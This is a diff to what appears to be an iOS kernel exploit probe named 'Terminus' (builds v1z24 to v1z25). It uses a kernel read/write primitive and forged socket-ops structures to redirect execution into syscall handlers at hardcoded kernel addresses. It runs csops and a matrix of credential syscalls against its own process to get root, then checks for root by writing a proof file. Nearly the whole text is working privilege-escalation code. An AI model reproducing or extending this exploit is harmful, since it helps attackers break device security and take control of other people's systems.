@@ -525,6 +525,7 @@ static uint64_t P21RtPtr(uint64_t raw, uint64_t kslide) {
 static int gFdSock = -1;
 static uint64_t gSockSo = 0, gOrigSopRaw = 0, gOrig228 = 0, gOrig230 = 0, gOrig18 = 0, gOrig8 = 0;
 static uint64_t gFakeSop = 0, gFakePru = 0, gKslide = 0, gPageAlias = 0;
+static uint64_t gCsBuf[64];
 
 static void ParkForever(const char* tag, uint64_t a, uint64_t b) {
     TXMP1_LOG(@"PARK_FOREVER tag=%s a=%#llx b=%#llx - no deinit", tag, a, b);
@@ -540,7 +541,7 @@ static void CheckRootState(const char* tag) {
         int fd = open(p, O_WRONLY | O_CREAT | O_TRUNC, 0644);
         TXMP1_LOG(@"ROOT_CANDIDATE[%s] open(%s) fd=%d errno=%d", tag, p, fd, fd >= 0 ? 0 : errno);
         if (fd >= 0) {
-            const char* msg = "root proof from Terminus v1z24\n";
+            const char* msg = "root proof from Terminus v1z25\n";
             write(fd, msg, strlen(msg));
             close(fd);
             TXMP1_LOG(@"ROOT_PROVEN_FILE_WRITE_OK[%s] getuid=%d geteuid=%d", tag, getuid(), geteuid());
@@ -586,8 +587,8 @@ static int RunBindOuter(const char* tag, uint64_t outerSlotStatic, int useDalt, 
 
     int br = -99, be = -1;
     if (wok && rbSo == gFakeSop && rb8 == masked8 && rb18 == (useDalt ? C : gOrig18)) {
-        TXMP1_LOG(@"RUN[%s] pre-bind outer=%#llx dalt=%d inner=%#llx x0=%#llx so8=%#llx so18=%#llx",
-                  tag, outerSlotStatic, useDalt, innerSlotStatic, x0Inner, rb8, rb18);
+        TXMP1_LOG(@"RUN[%s] pre-bind dalt=%d inner=%#llx x0=%#llx u0=%#llx u1=%#llx u2=%#llx u3=%#llx",
+                  tag, useDalt, innerSlotStatic, x0Inner, u0, u1, u2, u3);
         struct sockaddr_in sa;
         memset(&sa, 0, sizeof(sa));
         sa.sin_len = 16;
@@ -630,11 +631,11 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       signal(SIGPIPE, SIG_IGN);
       P1rInstallTrap();
       NSString* docsDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z24.log"];
+      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z25.log"];
       gTraceFd = open([tracePath UTF8String], O_WRONLY | O_CREAT | O_TRUNC, 0644);
       int dfd = open([docsDir UTF8String], O_RDONLY);
       if (dfd >= 0) { fsync(dfd); close(dfd); }
-      TXMP1_LOG(@"TXMP1 PROBE START v1z24 (Build 4 of 5: so8 low32=0 bypass + D_alt 0x6df674 JOP validation)");
+      TXMP1_LOG(@"TXMP1 PROBE START v1z25 (Build 5 of 5 FINAL: D_alt cred matrix + csops copyout + sysent311)");
       int st = -1;
       for (int attempt = 0; attempt < 6; attempt++) {
           st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
@@ -662,8 +663,8 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       if (RCDemoResolveProcByPID(getpid(), &selfProc) && selfProc) {
           proc_ro = P20Canon39(TXMP1Read64(selfProc + 0x18));
           ucSelf = P20Canon39(TXMP1Read64(proc_ro + 0x30));
-          TXMP1_LOG(@"selfProc=%#llx proc_ro=%#llx ucSelf=%#llx csflags24=%#llx proc_ro_20=%#llx",
-                    selfProc, proc_ro, ucSelf, TXMP1Read64(proc_ro + 0x24), TXMP1Read64(proc_ro + 0x20));
+          TXMP1_LOG(@"selfProc=%#llx proc_ro=%#llx ucSelf=%#llx csflags24=%#llx uid18=%#llx uid1c=%#llx",
+                    selfProc, proc_ro, ucSelf, TXMP1Read64(proc_ro + 0x24), TXMP1Read64(ucSelf + 0x18), TXMP1Read64(ucSelf + 0x1c));
       }
       if (RCDemoResolveProcByPID(1, &rootProc) && rootProc) {
           uint64_t rpro = P20Canon39(TXMP1Read64(rootProc + 0x18));
@@ -684,12 +685,6 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           pruRt = sock_sop ? P21RtPtr(TXMP1Read64(sock_sop + 0x48), kslide) : 0;
       }
       TXMP1_LOG(@"SO_META so=%#llx origSopRaw=%#llx sock_sop=%#llx pruRt=%#llx", gSockSo, gOrigSopRaw, sock_sop, pruRt);
-      if (gSockSo) {
-          for (int k = 0; k < 12; k++) {
-              TXMP1_LOG(@"SO_Q[%d] off=0x%x val=%#llx", k, k*8, TXMP1Read64(gSockSo + k*8));
-          }
-          TXMP1_LOG(@"SO_Q21c off=0x21c val=%#llx SO_Q220 val=%#llx", TXMP1Read64(gSockSo + 0x21c), TXMP1Read64(gSockSo + 0x220));
-      }
 
       int passCount = 0;
       BOOL chainReady = NO;
@@ -716,7 +711,7 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           if (wok) wok = (krw_kwrite64(gFakeSop + 0x60, 0) == KRWStatusOK);
           if (wok) wok = (krw_kwrite64(gFakeSop + 0x68, 0) == KRWStatusOK);
           if (wok) wok = (krw_kwrite64(gFakeSop + 0x70, 0) == KRWStatusOK);
-          TXMP1_LOG(@"SETUP wok=%d orig228=%#llx orig230=%#llx orig18=%#llx orig8=%#llx", wok, gOrig228, gOrig230, gOrig18, gOrig8);
+          TXMP1_LOG(@"SETUP wok=%d orig8=%#llx orig18=%#llx", wok, gOrig8, gOrig18);
 
           int br = -99;
           if (wok) {
@@ -730,29 +725,33 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
               TXMP1_LOG(@"C1 D_alt inner F_test br=%d errno=%#x (expect 0xc02d)", br, be1);
               if (be1 == 0xc02d) { passCount++; chainReady = YES; }
           }
+
           if (wok && chainReady) {
-              uint64_t c30 = 0;
-              int be2 = RunBindOuter("C2", 0xfffffff00acf55a8ULL, 1, 0xfffffff007e0d3f8ULL,
-                                     0xCAFEBABEDEADBEEFULL, 0, 0, 0, 0, 0xdeadbeefULL, &br, &c30);
-              TXMP1_LOG(@"C2 D_alt inner str0xf2_to_x2 br=%d errno=%#x (expect 0) C30_after=%#llx (expect low32=0xf2)", br, be2, c30);
-              if ((c30 & 0xffffffffULL) == 0xf2) passCount++;
+              uint64_t cs0 = TXMP1Read64(proc_ro + 0x24);
+              // csops GET_STATUS (sysent[169] slot 0x7c163b0) with pid=0 (self via cur_proc) and pid=selfPid
+              uint64_t pidVals[2] = {0, (uint64_t)getpid()};
+              for (int i = 0; i < 2; i++) {
+                  memset(gCsBuf, 0, sizeof(gCsBuf));
+                  uint64_t c30 = 0;
+                  int beC = RunBindOuter("csops0", 0xfffffff00acf55a8ULL, 1, 0xfffffff007c163b0ULL,
+                                         selfProc, pidVals[i], 0, (uint64_t)&gCsBuf[0], 4, 0xaaaaaaaaULL, &br, &c30);
+                  TXMP1_LOG(@"CSOPS_GET[%d] pid=%#llx be=%#x csflags_krw=%#llx gCsBuf0=%#llx csflags_low=%#llx (before=%#llx)",
+                            i, pidVals[i], beC, TXMP1Read64(proc_ro + 0x24), gCsBuf[0], (uint64_t)((uint32_t)TXMP1Read64(proc_ro + 0x24)), cs0);
+                  if (gCsBuf[0] != 0) passCount++;
+              }
 
-              // C3: inner ldr w8,[x0,#0x24]; str w8,[x2]; mov w0,#0; ret -> reads [C+0x38]=u0 low32 into C+0x30
-              uint64_t c30_3 = 0;
-              uint64_t x0C3 = (gPageAlias + 0x3000) + 0x14;
-              int be3 = RunBindOuter("C3", 0xfffffff00acf55a8ULL, 1, 0xfffffff007c15b70ULL,
-                                     x0C3, 0x1122334455667788ULL, 0, 0, 0, 0x11111111ULL, &br, &c30_3);
-              TXMP1_LOG(@"C3 D_alt inner x0/x2 copy br=%d errno=%#x C30_after=%#llx (expect low32=0x55667788)", br, be3, c30_3);
-              if ((c30_3 & 0xffffffffULL) == 0x55667788) passCount++;
+              // sysent[311] slot 0x7c17100 with u1=0 (skips helper) -> audit/cred block path
+              uint64_t u0_311[2] = {0, 1};
+              for (int i = 0; i < 2; i++) {
+                  uint64_t c30 = 0;
+                  int be311 = RunBindOuter("s311", 0xfffffff00acf55a8ULL, 1, 0xfffffff007c17100ULL,
+                                           selfProc, u0_311[i], 0, 0, 0, 0xbbbb0000ULL + i, &br, &c30);
+                  TXMP1_LOG(@"SYS311[%d] u0=%llu be=%#x c30=%#llx getuid=%d geteuid=%d", i, u0_311[i], be311, c30, getuid(), geteuid());
+                  CheckRootState("after_s311");
+              }
 
-              // D0 baseline direct libc setuid(0) errno
-              errno = 0;
-              int sr0 = setuid(0);
-              TXMP1_LOG(@"D0 baseline libc setuid(0) ret=%d errno=%d uid=%d euid=%d", sr0, errno, getuid(), geteuid());
-              CheckRootState("baseline_after_setuid0");
-
-              // D1: syscall handlers via D_alt with x0=selfProc, uap[0..3]=0
-              uint64_t setuidSlots[6] = {
+              // Credential syscall uap integer matrix (pure integers, no pointer copyin risk)
+              uint64_t credSlots[6] = {
                   0xfffffff007c15600ULL, // 23 setuid
                   0xfffffff007c15fa8ULL, // 126
                   0xfffffff007c15fc0ULL, // 127
@@ -760,14 +759,24 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
                   0xfffffff007c164e8ULL, // 182
                   0xfffffff007c16500ULL  // 183
               };
-              for (int i = 0; i < 6; i++) {
-                  uint64_t c30D = 0;
-                  int beD = RunBindOuter("D_sys", setuidSlots[i] == 0 ? 0 : 0xfffffff00acf55a8ULL, 1, setuidSlots[i],
-                                         selfProc, 0, 0, 0, 0, 0x7777777700000000ULL | (uint64_t)i, &br, &c30D);
-                  TXMP1_LOG(@"D_syscall[%d] slot=%#llx br=%d errno=%#x c30=%#llx getuid=%d geteuid=%d",
-                            i, setuidSlots[i], br, beD, c30D, getuid(), geteuid());
-                  char lbl[32]; snprintf(lbl, sizeof(lbl), "d_sys_%d", i);
-                  CheckRootState(lbl);
+              uint64_t combos[4][3] = {
+                  {0, 0xffffffffULL, 0},
+                  {0xffffffffULL, 0, 0},
+                  {0, 501, 0},
+                  {501, 0, 0}
+              };
+              for (int s = 0; s < 6; s++) {
+                  for (int c = 0; c < 4; c++) {
+                      uint64_t c30 = 0;
+                      int beD = RunBindOuter("credM", 0xfffffff00acf55a8ULL, 1, credSlots[s],
+                                             selfProc, combos[c][0], combos[c][1], combos[c][2], 0,
+                                             0xcccc0000ULL | (s*16 + c), &br, &c30);
+                      TXMP1_LOG(@"CREDM[%d][%d] slot=%#llx be=%#x c30=%#llx getuid=%d geteuid=%d uid18=%#llx uid1c=%#llx csf=%#llx",
+                                s, c, credSlots[s], beD, c30, getuid(), geteuid(),
+                                TXMP1Read64(ucSelf + 0x18), TXMP1Read64(ucSelf + 0x1c), TXMP1Read64(proc_ro + 0x24));
+                      char lbl[32]; snprintf(lbl, sizeof(lbl), "credM_%d_%d", s, c);
+                      CheckRootState(lbl);
+                  }
               }
           }
       } else {
@@ -779,7 +788,7 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           ParkForever("quarantined_at_end", 0, 0);
       }
       int ds = krw_deinit();
-      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z24 complete passCount=%d uid=%d euid=%d",
+      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z25 complete passCount=%d uid=%d euid=%d",
                 ds, passCount, getuid(), geteuid());
       CheckRootState("after_krw_deinit");
       if (gTraceFd >= 0) { close(gTraceFd); gTraceFd = -1; }
